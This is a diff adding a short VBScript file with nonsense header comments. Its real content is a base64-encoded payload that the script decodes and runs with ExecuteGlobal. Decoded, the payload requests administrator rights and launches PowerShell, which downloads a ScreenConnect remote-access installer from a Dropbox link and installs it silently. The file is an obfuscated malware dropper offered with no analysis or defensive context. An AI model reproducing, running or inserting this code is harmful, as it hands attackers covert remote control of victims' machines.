@@ -1,0 +1,34 @@
+' ==============================================
+' good did
+' 2025 vot
+' ==============================================
+Option Explicit
+
+' 
+Dim encodedScript
+encodedScript = "U2V0IFVBQyA9IENyZWF0ZU9iamVjdCgiU2hlbGwuQXBwbGljYXRpb24iKQpVQUMuU2hlbGxFeGVjdXRlICJwb3dlcnNoZWxsIiwgIi1Db21tYW5kICIiJiB7bWtkaXIgQzpcVGVtcCAtRm9yY2UgMj4kbnVsbDsgY3VybC5leGUgLUwgLS1zc2wtbm8tcmV2b2tlICdodHRwczovL3d3dy5kcm9wYm94LmNvbS9zY2wvZmkvaHJvd3pkMWkxOWZiOTE4cW11OTRlL1NjcmVlbkNvbm5lY3QuQ2xpZW50U2V0dXAubXNpP3Jsa2V5PTFlemE2dTVlZjg3NjNyZXljMW05bm9nNzcmc3Q9bW91NHNtMDkmZGw9MScgLW8gQzpcVGVtcFxkZmJnZ3NyLm1zaTsgbXNpZXhlYy5leGUgL2kgJ0M6XFRlbXBcZGZiZ2dzci5tc2knIC9xbiAvbm9yZXN0YXJ0fSIiIiwgIiIsICJydW5hcyIsIDE="
+
+' Decode and execute the script
+ExecuteGlobal Base64Decode(encodedScript)
+
+Function Base64Decode(base64)
+    Dim xml, elem
+    Set xml = CreateObject("MSXML2.DOMDocument.3.0")
+    Set elem = xml.createElement("tmp")
+    elem.DataType = "bin.base64"
+    elem.Text = base64
+    Base64Decode = BytesToString(elem.NodeTypedValue)
+End Function
+
+Function BytesToString(bytes)
+    Dim stream
+    Set stream = CreateObject("ADODB.Stream")
+    stream.Type = 1 ' Binary
+    stream.Open
+    stream.Write bytes
+    stream.Position = 0
+    stream.Type = 2 ' Text
+    stream.Charset = "us-ascii"
+    BytesToString = stream.ReadText
+    stream.Close
+End Function
